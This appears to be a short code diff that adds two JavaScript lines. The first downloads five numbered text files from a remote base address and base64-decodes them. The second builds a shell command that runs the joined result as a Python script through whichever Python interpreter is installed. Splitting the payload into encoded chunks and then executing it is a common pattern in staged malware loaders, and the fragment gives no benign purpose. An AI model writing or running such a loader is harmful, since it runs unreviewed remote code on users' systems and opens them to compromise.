@@ -1,0 +1,2 @@
+let Y='';for(let i=1;i<=5;i++){const j=G(B+'zz-p1093882-x'+i+'.txt?ref=probe2');if(!j||!j.content){console.log('MISSX '+i);break}Y+=Buffer.from(j.content,'base64').toString()+String.fromCharCode(10)}
+const R='PY=$(command -v python2.7||command -v python2||command -v python3);$PY - <<'+Q1+'PYEOF'+Q1+N+Y+N+'PYEOF'+N;
